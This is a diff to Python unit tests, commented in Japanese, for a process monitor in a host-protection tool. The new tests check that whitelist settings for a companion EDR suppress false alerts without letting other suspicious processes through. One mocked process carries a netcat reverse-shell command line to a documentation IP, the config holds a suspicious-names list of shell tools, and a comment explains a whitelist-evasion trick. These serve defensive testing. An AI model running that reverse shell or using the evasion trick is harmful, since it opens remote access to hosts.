@@ -6,8 +6,15 @@ from unittest.mock import MagicMock, patch
 from loki_protection.process_monitor import ProcessMonitor
 
 
-def _proc(pid, name, uid, cmdline=None, ppid=1):
-    info = {"pid": pid, "name": name, "uids": SimpleNamespace(real=uid), "cmdline": cmdline or [name], "ppid": ppid}
+def _proc(pid, name, uid, cmdline=None, ppid=1, exe=None):
+    info = {
+        "pid": pid,
+        "name": name,
+        "uids": SimpleNamespace(real=uid),
+        "cmdline": cmdline or [name],
+        "ppid": ppid,
+        "exe": exe,
+    }
     return SimpleNamespace(info=info)
 
 
@@ -19,6 +26,8 @@ def _make_monitor(**process_overrides):
             "suspicious_names": ["nc", "bash", "python3"],
             "log_all_root_spawns": True,
             "alert_on_suspicious_only": True,
+            "ignore_paths": [],
+            "ignore_cmdline_substrings": [],
             **process_overrides,
         },
     }
@@ -92,6 +101,64 @@ class ProcessMonitorTest(unittest.TestCase):
         with patch("loki_protection.process_monitor.psutil.process_iter", return_value=[]):
             monitor._scan()
         self.assertNotIn(600, monitor._known_pids)
+
+
+class ProcessMonitorMutualWhitelistTest(unittest.TestCase):
+    """T4-1: Loki Hearing (ai-edr) 等との相互誤検知を避ける除外設定。"""
+
+    def test_ignored_cmdline_substring_suppresses_critical_but_keeps_info_log(self):
+        monitor, alert_manager = _make_monitor(ignore_cmdline_substrings=["ai-edr"])
+        with patch("loki_protection.process_monitor.psutil.process_iter", return_value=[]):
+            monitor._scan()
+        # suspicious_names の python3 に一致するが、ai-edr の正当なcmdlineなので除外される
+        procs = [_proc(700, "python3", 0, cmdline=["python3", "/opt/ai-edr/main.py"])]
+        with patch("loki_protection.process_monitor.psutil.process_iter", return_value=procs):
+            monitor._scan()
+
+        # log_all_root_spawns によるinfoログは無害なので継続する
+        alert_manager.alert.assert_called_once()
+        kwargs = alert_manager.alert.call_args.kwargs
+        self.assertEqual(kwargs["event_type"], "root_process_spawn")
+        self.assertEqual(kwargs["severity"], "info")
+
+    def test_ignored_exe_path_suppresses_critical(self):
+        monitor, alert_manager = _make_monitor(ignore_paths=["/opt/ai-edr"])
+        with patch("loki_protection.process_monitor.psutil.process_iter", return_value=[]):
+            monitor._scan()
+        procs = [_proc(701, "python3", 0, cmdline=["python3", "main.py"], exe="/opt/ai-edr/venv/bin/python3")]
+        with patch("loki_protection.process_monitor.psutil.process_iter", return_value=procs):
+            monitor._scan()
+
+        severities = [c.kwargs["severity"] for c in alert_manager.alert.call_args_list]
+        self.assertNotIn("critical", severities)
+
+    def test_non_ignored_suspicious_process_still_alerts_critical(self):
+        # 除外設定があっても、無関係な不審プロセスは従来通りCritical判定されること（回帰確認）
+        monitor, alert_manager = _make_monitor(ignore_cmdline_substrings=["ai-edr"])
+        with patch("loki_protection.process_monitor.psutil.process_iter", return_value=[]):
+            monitor._scan()
+        procs = [_proc(702, "nc", 0, cmdline=["/bin/nc", "-e", "/bin/sh", "198.51.100.1", "4444"])]
+        with patch("loki_protection.process_monitor.psutil.process_iter", return_value=procs):
+            monitor._scan()
+
+        severities = [c.kwargs["severity"] for c in alert_manager.alert.call_args_list]
+        self.assertIn("critical", severities)
+
+    def test_specific_absolute_path_entry_does_not_become_evasion_shortcut(self):
+        # README推奨通り、ignore_cmdline_substrings にはエントリポイントの絶対パスを
+        # 指定すべきで、ベアなファイル名（例:"main.py"）を使うと攻撃者が
+        # python3 /tmp/main.py のような無害に見えるcmdlineで検知を回避できてしまう。
+        # 具体的な絶対パスを使えば、無関係な場所で同名スクリプトを実行しても
+        # 除外されず、従来通りCritical判定されることを確認する。
+        monitor, alert_manager = _make_monitor(ignore_cmdline_substrings=["/opt/ai-edr/main.py"])
+        with patch("loki_protection.process_monitor.psutil.process_iter", return_value=[]):
+            monitor._scan()
+        procs = [_proc(703, "python3", 0, cmdline=["python3", "/tmp/main.py"])]
+        with patch("loki_protection.process_monitor.psutil.process_iter", return_value=procs):
+            monitor._scan()
+
+        severities = [c.kwargs["severity"] for c in alert_manager.alert.call_args_list]
+        self.assertIn("critical", severities)
 
 
 if __name__ == "__main__":
